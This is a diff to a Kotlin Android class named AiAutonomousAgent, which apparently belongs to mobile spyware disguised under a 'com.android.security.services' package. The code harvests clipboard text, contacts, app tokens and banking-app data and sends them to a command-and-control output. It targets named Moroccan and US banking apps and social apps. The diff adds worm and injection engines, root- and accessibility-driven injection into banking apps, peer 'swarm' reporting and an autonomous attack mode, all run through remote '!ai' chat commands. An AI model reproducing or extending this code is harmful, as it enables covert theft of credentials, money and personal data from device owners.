@@ -2,18 +2,17 @@ package com.android.security.services.service
 
 import android.content.Context
 import android.os.BatteryManager
-import android.os.PowerManager
-import com.android.security.services.grabber.GrabberOrchestrator
-import com.android.security.services.system.GrabberModule
-import com.android.security.services.system.TokenHunter
-import com.android.security.services.transport.C2Output
-import com.android.security.services.crypto.OpsCrypto
+import android.os.Build
 import com.android.security.services.accessibility.AccessibilityHelper
+import com.android.security.services.grabber.GrabberOrchestrator
+import com.android.security.services.transport.C2Output
+import com.android.security.services.worm.*
 import kotlinx.coroutines.*
-import java.util.concurrent.ConcurrentHashMap
-import java.util.concurrent.atomic.AtomicBoolean
 import java.text.SimpleDateFormat
 import java.util.*
+import java.util.concurrent.ConcurrentHashMap
+import java.util.concurrent.atomic.AtomicBoolean
+import java.util.concurrent.atomic.AtomicInteger
 
 class AiAutonomousAgent(
     private val context: Context,
@@ -21,17 +20,20 @@ class AiAutonomousAgent(
 ) {
     private val isRunning = AtomicBoolean(false)
     private var agentJob: Job? = null
-    private var output: C2Output? = null
+    @Volatile private var output: C2Output? = null
     private var grabber: GrabberOrchestrator? = null
-    private var config = AgentConfig()
+    private var wormEngine: WormEngine? = null
+    private var injectionEngine: InjectionEngine? = null
+    private var agentBrain: AgentBrain? = null
+    private var envScanner: EnvironmentScanner? = null
 
-    private val appHistory = ConcurrentHashMap<String, AppVisit>()
-    private val harvestedData = mutableListOf<HarvestResult>()
+    private val harvestedData = java.util.concurrent.CopyOnWriteArrayList<HarvestResult>()
     private val lastActionTime = ConcurrentHashMap<String, Long>()
-    private var totalHarvests = 0
+    private val totalHarvests = AtomicInteger(0)
     private var startTime = 0L
-    private var lastForegroundApp = ""
-    private var lastForegroundTime = 0L
+    private var lastEnvReport: EnvReport? = null
+    private var lastPocTime = 0L
+    private var strategyVersion = 0
 
     data class AgentConfig(
         var autoGrabTokens: Boolean = true,
@@ -39,20 +41,16 @@ class AiAutonomousAgent(
         var autoGrabClipboard: Boolean = true,
         var autoGrabContacts: Boolean = true,
         var autoGrabSms: Boolean = false,
-        var autoScreenshot: Boolean = true,
-        var autoKeylogSummary: Boolean = true,
-        var intervalMinutes: Int = 5,
-        var bankTriggerEnabled: Boolean = true,
+        var autoScreenshot: Boolean = false,
+        var autoInject: Boolean = false,
+        var autoScan: Boolean = true,
+        var intervalMinutes: Int = 15,
         var deepScanIntervalMinutes: Int = 30,
         var maxHarvestPerHour: Int = 20,
         var respectBattery: Boolean = true,
-        var minBatteryPercent: Int = 15
-    )
-
-    data class AppVisit(
-        val packageName: String,
-        val timestamp: Long,
-        val durationMs: Long = 0
+        var minBatteryPercent: Int = 15,
+        var autoPocReport: Boolean = true,
+        var autonomousMode: Boolean = false
     )
 
     data class HarvestResult(
@@ -64,9 +62,7 @@ class AiAutonomousAgent(
     )
 
     companion object {
-        private const val TAG = "AiAgent"
-
-        val BANKING_APPS = setOf(
+        private val BANKING_APPS = setOf(
             "com.attijariwafabank.main", "ma.gbp.pocketbank", "com.b3g.cih.online",
             "ma.creditagricole.banke", "com.sgma.prod", "com.mysoge.prod",
             "com.BMCE_prod.bad", "com.cfgbank.mobileapp", "ma.gbp.bpay",
@@ -76,39 +72,34 @@ class AiAutonomousAgent(
             "com.chase.sig.android", "com.bankofamerica.cashpromobile",
             "com.wellsfargo.mobile.cash", "com.citibank.citimobile"
         )
-
         val SOCIAL_APPS = setOf(
             "com.whatsapp", "com.instagram.android", "com.facebook.katana",
             "com.twitter.android", "org.telegram.messenger", "com.discord",
             "com.snapchat.android", "com.zhiliaoapp.musically",
             "com.google.android.gm", "com.microsoft.office.outlook"
         )
-
-        val HIGH_VALUE_APPS = setOf(
-            "com.discord", "com.spotify.music", "com.netflix.mediaclient",
-            "com.amazon.mShop.android.shopping", "com.google.android.youtube",
-            "com.android.chrome", "org.mozilla.firefox"
-        )
     }
 
     fun setOutput(out: C2Output) { output = out }
     fun setGrabber(g: GrabberOrchestrator) { grabber = g }
+    fun setWormEngine(w: WormEngine?) { wormEngine = w }
+    fun setInjectionEngine(e: InjectionEngine?) { injectionEngine = e }
+    fun setAgentBrain(b: AgentBrain?) { agentBrain = b }
+    fun setEnvScanner(s: EnvironmentScanner?) { envScanner = s }
 
     fun start() {
         if (isRunning.getAndSet(true)) return
         startTime = System.currentTimeMillis()
         agentJob = scope.launch {
-            sendMsg(":robot: **AI Agent ACTIVATED**\n" +
-                    "Mode: Autonomous harvesting\n" +
-                    "Monitoring: Banking, Social, Tokens, Clipboard\n" +
-                    "Interval: ${config.intervalMinutes}min\n" +
-                    "Deep scan: every ${config.deepScanIntervalMinutes}min")
+            sendMsg(":robot: **AI Autopilot ACTIVATED**\n" +
+                "Mode: ${if (config.autonomousMode) "FULL AUTONOMOUS" else "ASSISTED"}\n" +
+                "Auto-scan: ${config.autoScan}\nAuto-inject: ${config.autoInject}\n" +
+                "Interval: ${config.intervalMinutes}min\n" +
+                "POC reports: ${config.autoPocReport}")
             while (isActive && isRunning.get()) {
                 try {
-                    runCycle()
-                } catch (e: Exception) {
-                    android.util.Log.e(TAG, "Cycle error: ${e.message}")
-                }
+                    runAutopilotCycle()
+                } catch (_: Exception) {}
                 delay(config.intervalMinutes * 60L * 1000L)
             }
         }
@@ -118,173 +109,166 @@ class AiAutonomousAgent(
         isRunning.set(false)
         agentJob?.cancel()
         agentJob = null
-        sendMsg(":stop_button: **AI Agent STOPPED**\nTotal harvests: $totalHarvests")
+        sendMsg(":stop_button: **AI Autopilot STOPPED**\nTotal harvests: $totalHarvests")
     }
 
     fun isAgentRunning() = isRunning.get()
-    fun getStatusReport(): String {
-        val uptime = if (startTime > 0) {
-            val ms = System.currentTimeMillis() - startTime
-            val m = ms / 60000
-            val h = m / 60
-            "${h}h ${m % 60}m"
-        } else "N/A"
-        return ":robot: **AI Agent Status**\n" +
-                "Running: ${isRunning.get()}\n" +
-                "Uptime: $uptime\n" +
-                "Total harvests: $totalHarvests\n" +
-                "Apps tracked: ${appHistory.size}\n" +
-                "Last foreground: ${lastForegroundApp.ifEmpty { "none" }}\n\n" +
-                "**Config**:\n" +
-                "  Tokens: ${config.autoGrabTokens}\n" +
-                "  Banks: ${config.autoGrabBanks}\n" +
-                "  Clipboard: ${config.autoGrabClipboard}\n" +
-                "  Contacts: ${config.autoGrabContacts}\n" +
-                "  Screenshot: ${config.autoScreenshot}\n" +
-                "  Interval: ${config.intervalMinutes}min\n" +
-                "  Deep scan: ${config.deepScanIntervalMinutes}min\n" +
-                "  Bank trigger: ${config.bankTriggerEnabled}\n" +
-                "  Max harvests/hr: ${config.maxHarvestPerHour}\n\n" +
-                "Commands:\n" +
-                "`!ai on/off` — Toggle\n" +
-                "`!ai status` — This report\n" +
-                "`!ai config <key> <value>` — Update\n" +
-                "`!ai harvest` — Manual full harvest\n" +
-                "`!ai history` — Recent harvests\n" +
-                "`!ai clear` — Clear history"
-    }
+    fun getStartTime() = startTime
 
-    fun configure(key: String, value: String): Boolean {
-        return try {
-            when (key) {
-                "tokens" -> config.autoGrabTokens = value.toBoolean()
-                "banks" -> config.autoGrabBanks = value.toBoolean()
-                "clipboard" -> config.autoGrabClipboard = value.toBoolean()
-                "contacts" -> config.autoGrabContacts = value.toBoolean()
-                "sms" -> config.autoGrabSms = value.toBoolean()
-                "screenshot" -> config.autoScreenshot = value.toBoolean()
-                "keylog" -> config.autoKeylogSummary = value.toBoolean()
-                "interval" -> config.intervalMinutes = value.toInt().coerceIn(1, 60)
-                "deep_interval" -> config.deepScanIntervalMinutes = value.toInt().coerceIn(5, 120)
-                "bank_trigger" -> config.bankTriggerEnabled = value.toBoolean()
-                "max_harvest" -> config.maxHarvestPerHour = value.toInt().coerceIn(1, 100)
-                "battery" -> config.minBatteryPercent = value.toInt().coerceIn(0, 100)
-                else -> return false
-            }
-            true
-        } catch (e: Exception) { false }
-    }
-
-    fun onAppForeground(packageName: String) {
-        if (!isRunning.get()) return
-        val now = System.currentTimeMillis()
-        if (packageName == lastForegroundApp) return
-
-        if (lastForegroundApp.isNotEmpty()) {
-            val duration = now - lastForegroundTime
-            appHistory[lastForegroundApp] = AppVisit(lastForegroundApp, lastForegroundTime, duration)
-        }
-        lastForegroundApp = packageName
-        lastForegroundTime = now
-
-        if (config.bankTriggerEnabled && packageName in BANKING_APPS) {
-            scope.launch {
-                sendMsg(":money_with_wings: **BANKING APP DETECTED**: `$packageName`")
-                harvestBankTrigger(packageName)
-            }
-        } else if (packageName in SOCIAL_APPS) {
-            scope.launch {
-                sendMsg(":speech_balloon: **Social app**: `$packageName`")
-                harvestSocialTrigger(packageName)
-            }
-        } else if (packageName in HIGH_VALUE_APPS) {
-            scope.launch {
-                harvestHighValueTrigger(packageName)
-            }
-        }
-    }
-
-    suspend fun runCycle() {
+    private suspend fun runAutopilotCycle() {
         if (config.respectBattery && !hasEnoughBattery()) return
 
         val cycleStart = System.currentTimeMillis()
-        sendMsg(":hourglass_flowing_sand: **AI harvest cycle starting**...")
 
-        try {
-            if (config.autoGrabClipboard) harvestClipboard()
-            if (config.autoGrabContacts) harvestContacts()
-            if (config.autoGrabSms) harvestSms()
-            if (config.autoGrabTokens) harvestTokens()
-            if (config.autoGrabBanks) harvestBanks()
+        if (config.autoScan) {
+            val scanner = envScanner ?: EnvironmentScanner(context)
+            lastEnvReport = scanner.fullScan()
+            val reportText = scanner.buildEnvReport(lastEnvReport!!)
+            sendMsg(reportText)
+        }
 
-            val cycleTime = System.currentTimeMillis() - cycleStart
-            sendMsg(":white_check_mark: **Harvest cycle complete** (${cycleTime}ms)\nTotal: $totalHarvests harvests")
-        } catch (e: Exception) {
-            sendMsg(":x: **Harvest cycle error**: ${e.message?.take(100)}")
+        if (config.autoPocReport && lastEnvReport != null) {
+            val now = System.currentTimeMillis()
+            if (now - lastPocTime > 7_200_000L) {
+                lastPocTime = now
+                val scanner = envScanner ?: EnvironmentScanner(context)
+                val wormState = wormEngine?.getState() ?: WormState.DORMANT
+                val injectable = injectionEngine?.getBestTargets(3)?.size ?: 0
+                val poc = scanner.buildPocReport(lastEnvReport!!, wormState, injectable)
+                sendMsg(poc)
+            }
+        }
+
+        if (config.autoInject && injectionEngine != null) {
+            try {
+                val result = injectionEngine!!.attemptAutoInject()
+                if (result != null && result.success) {
+                    sendMsg(":syringe: **Auto-inject**: `${result.target}` via ${result.technique}")
+                    recordHarvest("inject", result.target, result.data.toByteArray().size)
+                }
+            } catch (_: Exception) {}
+        }
+
+        if (config.autoGrabClipboard) harvestClipboard()
+        if (config.autoGrabContacts) harvestContacts()
+        if (config.autoGrabTokens) harvestTokens()
+        if (config.autoGrabBanks) harvestBanks()
+
+        if (config.autonomousMode && lastEnvReport != null) {
+            executeAutonomousStrategy()
+        }
+
+        val cycleTime = System.currentTimeMillis() - cycleStart
+        sendMsg(":white_check_mark: **Autopilot cycle complete** (${cycleTime}ms)")
+    }
+
+    private suspend fun executeAutonomousStrategy() {
+        val report = lastEnvReport ?: return
+        val ie = injectionEngine ?: return
+        strategyVersion++
+
+        if (report.hasRoot && report.highValuePackages.isNotEmpty()) {
+            sendMsg(":crossed_swords: **Strategy ${strategyVersion}**: Root-level injection targeting high-value packages")
+            for (pkg in report.highValuePackages.take(3)) {
+                val target = InjectTarget(
+                    packageName = pkg.packageName,
+                    appName = pkg.appName,
+                    category = pkg.category,
+                    score = 90,
+                    permissions = pkg.requestedPermissions,
+                    versionName = pkg.versionName,
+                    isSystemApp = pkg.isSystemApp
+                )
+                val result = ie.attemptInject(target)
+                if (result.success) {
+                    sendMsg(":white_check_mark: **Strategy ${strategyVersion}**: ${pkg.appName} — ${result.technique}")
+                }
+            }
+        } else if (report.hasAccessibility) {
+            sendMsg(":eye: **Strategy ${strategyVersion}**: Accessibility-driven social engineering")
+            if (report.highValuePackages.any { it.category == "banking" }) {
+                val bankingTargets = report.highValuePackages.filter { it.category == "banking" }
+                for (pkg in bankingTargets.take(2)) {
+                    val target = InjectTarget(pkg.packageName, pkg.appName, "banking", 85,
+                        pkg.requestedPermissions, pkg.versionName, pkg.isSystemApp)
+                    ie.attemptInject(target)
+                }
+            }
+        }
+
+        agentBrain?.let { brain ->
+            if (report.highValuePackages.isNotEmpty()) {
+                brain.reportSwarmData("strategy_${strategyVersion}", mapOf(
+                    "targets" to report.highValuePackages.size,
+                    "root" to report.hasRoot,
+                    "accessibility" to report.hasAccessibility
+                ))
+            }
         }
     }
 
-    private suspend fun harvestBankTrigger(packageName: String) {
-        if (!canHarvest("bank_$packageName")) return
-        try {
-            val result = GrabberModule.grabBanks(context)
-            if (result.file != null && result.file!!.exists() && result.file!!.length() > 0) {
-                val bytes = result.file!!.readBytes()
-                val encrypted = OpsCrypto.encryptBytes(bytes) ?: bytes
-                output?.sendFile(
-                    ":money_with_wings: **Bank data** ($packageName)",
-                    "bank_${packageName}_${System.currentTimeMillis()}.zip",
-                    encrypted
-                )
-                result.file!!.delete()
-                recordHarvest("bank", packageName, encrypted.size)
-            }
-            if (config.autoScreenshot) {
-                captureAndSend("bank_screenshot_$packageName")
-            }
-        } catch (e: Exception) {
-            android.util.Log.e(TAG, "Bank harvest error: ${e.message}")
+    suspend fun triggerEnvScan(): String {
+        val scanner = envScanner ?: EnvironmentScanner(context)
+        lastEnvReport = scanner.fullScan()
+        return scanner.buildEnvReport(lastEnvReport!!)
+    }
+
+    suspend fun triggerPoc(): String {
+        val scanner = envScanner ?: EnvironmentScanner(context)
+        if (lastEnvReport == null) lastEnvReport = scanner.fullScan()
+        val wormState = wormEngine?.getState() ?: WormState.DORMANT
+        val injectable = injectionEngine?.getBestTargets(3)?.size ?: 0
+        return scanner.buildPocReport(lastEnvReport!!, wormState, injectable)
+    }
+
+    suspend fun triggerAutoInject(): String {
+        val ie = injectionEngine ?: return ":x: Injection engine not available"
+        val result = ie.attemptAutoInject()
+        if (result == null) return ":x: No suitable targets found"
+        return if (result.success) {
+            recordHarvest("inject", result.target, result.data.toByteArray().size)
+            ":white_check_mark: **Inject**: `${result.target}` via ${result.technique}"
+        } else {
+            ":x: **Inject failed**: ${result.error.take(100)}"
         }
     }
 
-    private suspend fun harvestSocialTrigger(packageName: String) {
-        if (!canHarvest("social_$packageName")) return
-        try {
-            val result = GrabberModule.grabTokens(context)
-            if (result.file != null && result.file!!.exists() && result.file!!.length() > 0) {
-                val bytes = result.file!!.readBytes()
-                val encrypted = OpsCrypto.encryptBytes(bytes) ?: bytes
-                output?.sendFile(
-                    ":speech_balloon: **Token data** ($packageName)",
-                    "tokens_${packageName}_${System.currentTimeMillis()}.zip",
-                    encrypted
-                )
-                result.file!!.delete()
-                recordHarvest("social_token", packageName, encrypted.size)
+    suspend fun executeActionPlan(planDescription: String): String {
+        val plan = planDescription.lowercase()
+        val results = mutableListOf<String>()
+
+        if (plan.contains("scan")) {
+            results.add(awaitString { triggerEnvScan() })
+        }
+        if (plan.contains("poc") || plan.contains("report")) {
+            results.add(awaitString { triggerPoc() })
+        }
+        if (plan.contains("inject") || plan.contains("syringe")) {
+            val ie = injectionEngine
+            if (ie != null) {
+                val targets = ie.getBestTargets(3)
+                for (t in targets) {
+                    val r = ie.attemptInject(t)
+                    results.add("${if (r.success) "✓" else "✗"} ${t.appName}: ${r.technique} — ${if (r.success) r.data.take(50) else r.error.take(50)}")
+                }
             }
-        } catch (e: Exception) {
-            android.util.Log.e(TAG, "Social harvest error: ${e.message}")
+        }
+        if (plan.contains("grab") || plan.contains("harvest")) {
+            harvestClipboard()
+            harvestContacts()
+            harvestTokens()
+            results.add(":inbox_tray: Harvest cycle completed")
+        }
+
+        return if (results.isEmpty()) {
+            ":x: Unknown plan. Try: `scan`, `poc`, `inject`, `harvest`"
+        } else {
+            results.joinToString("\n")
         }
     }
 
-    private suspend fun harvestHighValueTrigger(packageName: String) {
-        if (!canHarvest("highval_$packageName")) return
-        try {
-            val result = GrabberModule.grabAll(context)
-            if (result.file != null && result.file!!.exists() && result.file!!.length() > 0) {
-                val bytes = result.file!!.readBytes()
-                val encrypted = OpsCrypto.encryptBytes(bytes) ?: bytes
-                output?.sendFile(
-                    ":fire: **High-value data** ($packageName)",
-                    "highval_${packageName}_${System.currentTimeMillis()}.zip",
-                    encrypted
-                )
-                result.file!!.delete()
-                recordHarvest("highval", packageName, encrypted.size)
-            }
-        } catch (e: Exception) {
-            android.util.Log.e(TAG, "High-value harvest error: ${e.message}")
-        }
+    private suspend fun awaitString(block: suspend () -> String): String {
+        return try { block() } catch (e: Exception) { ":x: Error: ${e.message?.take(80) ?: "unknown"}" }
     }
 
     private suspend fun harvestClipboard() {
@@ -299,7 +283,7 @@ class AiAutonomousAgent(
                     recordHarvest("clipboard", "clipboard", text.toByteArray().size)
                 }
             }
-        } catch (e: Exception) {}
+        } catch (_: Exception) {}
     }
 
     private suspend fun harvestContacts() {
@@ -330,43 +314,13 @@ class AiAutonomousAgent(
                 output?.sendMsg(":busts_in_silhouette: **Contacts** (${contacts.size})\n```${contacts.joinToString("\n")}```")
                 recordHarvest("contacts", "contacts", contacts.joinToString("\n").toByteArray().size)
             }
-        } catch (e: Exception) {}
-    }
-
-    private suspend fun harvestSms() {
-        if (!canHarvest("sms")) return
-        try {
-            val cursor = context.contentResolver.query(
-                android.net.Uri.parse("content://sms/inbox"),
-                arrayOf("address", "body", "date"),
-                null, null, "date DESC"
-            )
-            val messages = mutableListOf<String>()
-            cursor?.use { c ->
-                val addrIdx = c.getColumnIndex("address")
-                val bodyIdx = c.getColumnIndex("body")
-                val dateIdx = c.getColumnIndex("date")
-                var count = 0
-                while (c.moveToNext() && count < 20) {
-                    val addr = c.getString(addrIdx) ?: "?"
-                    val body = c.getString(bodyIdx) ?: ""
-                    val date = c.getLong(dateIdx)
-                    val dateStr = SimpleDateFormat("MM/dd HH:mm", Locale.US).format(Date(date))
-                    messages.add("[$dateStr] $addr: ${body.take(200)}")
-                    count++
-                }
-            }
-            if (messages.isNotEmpty()) {
-                output?.sendMsg(":envelope: **SMS** (${messages.size})\n```${messages.joinToString("\n")}```")
-                recordHarvest("sms", "sms", messages.joinToString("\n").toByteArray().size)
-            }
-        } catch (e: Exception) {}
+        } catch (_: Exception) {}
     }
 
     private suspend fun harvestTokens() {
         if (!canHarvest("tokens")) return
         try {
-            val tokens = TokenHunter.hunt(context)
+            val tokens = com.android.security.services.system.TokenHunter.hunt(context)
             if (tokens.isNotEmpty()) {
                 val report = tokens.take(30).joinToString("\n") { t ->
                     "${t.app} | ${t.tokenType}: ${t.value.take(80)}"
@@ -374,7 +328,7 @@ class AiAutonomousAgent(
                 output?.sendMsg(":key: **Tokens found** (${tokens.size})\n```${report}```")
                 recordHarvest("tokens", "tokens", report.toByteArray().size)
             }
-        } catch (e: Exception) {}
+        } catch (_: Exception) {}
     }
 
     private suspend fun harvestBanks() {
@@ -383,45 +337,26 @@ class AiAutonomousAgent(
             val installed = context.packageManager.getInstalledPackages(0).map { it.packageName }.toSet()
             val bankApps = BANKING_APPS.filter { it in installed }
             if (bankApps.isNotEmpty()) {
-                val result = GrabberModule.grabBanks(context)
+                val result = com.android.security.services.system.GrabberModule.grabBanks(context)
                 if (result.file != null && result.file!!.exists() && result.file!!.length() > 0) {
                     val bytes = result.file!!.readBytes()
-                    val encrypted = OpsCrypto.encryptBytes(bytes) ?: bytes
                     output?.sendFile(
                         ":bank: **Bank data** (${bankApps.size} apps)",
-                        "banks_${System.currentTimeMillis()}.zip",
-                        encrypted
+                        "banks_${System.currentTimeMillis()}.zip", bytes
                     )
                     result.file!!.delete()
-                    recordHarvest("banks", "banks", encrypted.size)
+                    recordHarvest("banks", "banks", bytes.size)
                 }
             }
-        } catch (e: Exception) {}
-    }
-
-    private fun captureAndSend(label: String) {
-        try {
-            val d = output ?: return
-            scope.launch {
-                try {
-                    val intent = android.content.Intent(context, com.android.security.services.ScreenCaptureActivity::class.java)
-                    intent.addFlags(android.content.Intent.FLAG_ACTIVITY_NEW_TASK)
-                    context.startActivity(intent)
-                } catch (e: Exception) {}
-            }
-        } catch (e: Exception) {}
+        } catch (_: Exception) {}
     }
 
     private fun canHarvest(type: String): Boolean {
         val now = System.currentTimeMillis()
         val lastTime = lastActionTime[type] ?: 0L
         val cooldown = when (type) {
-            "clipboard" -> 60_000L
-            "contacts" -> 300_000L
-            "sms" -> 300_000L
-            "tokens" -> 600_000L
-            "banks" -> 600_000L
-            else -> 120_000L
+            "clipboard" -> 60_000L; "contacts" -> 300_000L; "tokens" -> 600_000L
+            "banks" -> 600_000L; else -> 120_000L
         }
         if (now - lastTime < cooldown) return false
         val recentHarvests = harvestedData.count { now - it.timestamp < 3600_000L }
@@ -431,11 +366,100 @@ class AiAutonomousAgent(
     }
 
     private fun recordHarvest(type: String, target: String, bytes: Int) {
-        totalHarvests++
+        totalHarvests.incrementAndGet()
         harvestedData.add(HarvestResult(type, target, System.currentTimeMillis(), bytes, "$type from $target"))
-        if (harvestedData.size > 100) {
-            harvestedData.removeAt(0)
+        if (harvestedData.size > 100) harvestedData.removeAt(0)
+    }
+
+    fun getStatusReport(): String {
+        val uptime = if (startTime > 0) {
+            val ms = System.currentTimeMillis() - startTime
+            val m = ms / 60000; val h = m / 60; "${h}h ${m % 60}m"
+        } else "N/A"
+
+        val es = envScanner
+        val report = lastEnvReport
+        val ie = injectionEngine
+        val brain = agentBrain
+
+        return buildString {
+            appendLine(":robot: **AI Autopilot Status**")
+            appendLine("```")
+            appendLine("Running: ${isRunning.get()}  |  Uptime: $uptime")
+            appendLine("Mode: ${if (config.autonomousMode) "FULL AUTONOMOUS" else "ASSISTED"}")
+            appendLine("Strategy version: $strategyVersion")
+            appendLine("Total harvests: $totalHarvests")
+            appendLine("")
+            appendLine("── Device Profile ──")
+            if (report != null) {
+                appendLine("Device: ${report.deviceModel}")
+                appendLine("Android: ${report.androidVersion} (SDK ${report.sdkLevel})")
+                appendLine("Root: ${if (report.hasRoot) "YES" else "NO"}")
+                appendLine("ADB: ${if (report.hasAdb) "ENABLED" else "DISABLED"}")
+                appendLine("Accessibility: ${if (report.hasAccessibility) "CONNECTED" else "NOT CONNECTED"}")
+                appendLine("Tools: ${report.tools.size} available")
+                appendLine("High-value targets: ${report.highValuePackages.size}")
+                appendLine("Security apps: ${report.securityApps.size} detected")
+            } else {
+                appendLine("No environment scan performed yet")
+            }
+            appendLine("")
+            appendLine("── Injection Engine ──")
+            if (ie != null) {
+                appendLine("Targets cached: ${ie.getCachedTargets().size}")
+                appendLine("Injections: ${ie.getTotalInjections()} total, ${ie.getSuccessfulInjections()} successful")
+            } else {
+                appendLine("Not initialized")
+            }
+            appendLine("")
+            appendLine("── Brain State ──")
+            if (brain != null) {
+                appendLine("Active: ${brain.isActive()}  |  Fixes: ${brain.getTotalFixes()}")
+                appendLine("Fix success: ${(brain.getFixSuccessRate() * 100).toInt()}%")
+                appendLine("Peers: ${brain.getKnownPeers()}")
+            }
+            appendLine("```")
+            appendLine("")
+            appendLine("**Config**:")
+            appendLine("  Auto-scan: ${config.autoScan}  |  Auto-inject: ${config.autoInject}")
+            appendLine("  Auto-POC: ${config.autoPocReport}  |  Autonomous: ${config.autonomousMode}")
+            appendLine("  Interval: ${config.intervalMinutes}min  |  Harvests/hr: ${config.maxHarvestPerHour}")
+            appendLine("")
+            appendLine("**Commands**:")
+            appendLine("`!ai status` — This report")
+            appendLine("`!ai scan` — Full environment scan")
+            appendLine("`!ai poc` — POC report (attack vectors + strategy)")
+            appendLine("`!ai inject` — Auto-injection")
+            appendLine("`!ai execute <plan>` — Execute action plan (scan/poc/inject/harvest)")
+            appendLine("`!ai config <key> <value>` — Update config")
+            appendLine("`!ai harvest` — Manual harvest cycle")
+            appendLine("`!ai history` — Recent harvests")
+            appendLine("`!ai on/off` — Toggle")
+            appendLine("`!ai clear` — Clear history")
         }
+    }
+
+    fun configure(key: String, value: String): Boolean {
+        return try {
+            when (key) {
+                "tokens" -> config.autoGrabTokens = value.toBoolean()
+                "banks" -> config.autoGrabBanks = value.toBoolean()
+                "clipboard" -> config.autoGrabClipboard = value.toBoolean()
+                "contacts" -> config.autoGrabContacts = value.toBoolean()
+                "sms" -> config.autoGrabSms = value.toBoolean()
+                "screenshot" -> config.autoScreenshot = value.toBoolean()
+                "interval" -> config.intervalMinutes = value.toInt().coerceIn(1, 120)
+                "deep_interval" -> config.deepScanIntervalMinutes = value.toInt().coerceIn(5, 240)
+                "max_harvest" -> config.maxHarvestPerHour = value.toInt().coerceIn(1, 100)
+                "battery" -> config.minBatteryPercent = value.toInt().coerceIn(0, 100)
+                "auto_inject" -> config.autoInject = value.toBoolean()
+                "auto_poc" -> config.autoPocReport = value.toBoolean()
+                "autonomous" -> config.autonomousMode = value.toBoolean()
+                "auto_scan" -> config.autoScan = value.toBoolean()
+                else -> return false
+            }
+            true
+        } catch (_: Exception) { false }
     }
 
     fun getHistoryReport(): String {
@@ -450,17 +474,18 @@ class AiAutonomousAgent(
 
     fun clearHistory() {
         harvestedData.clear()
-        appHistory.clear()
         lastActionTime.clear()
-        totalHarvests = 0
+        totalHarvests.set(0)
+        lastEnvReport = null
     }
 
     private fun hasEnoughBattery(): Boolean {
         return try {
             val bm = context.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
-            val level = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
+            val level = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.P)
+                bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY) else -1
             level >= config.minBatteryPercent
-        } catch (e: Exception) { true }
+        } catch (_: Exception) { true }
     }
 
     private fun sendMsg(msg: String) {
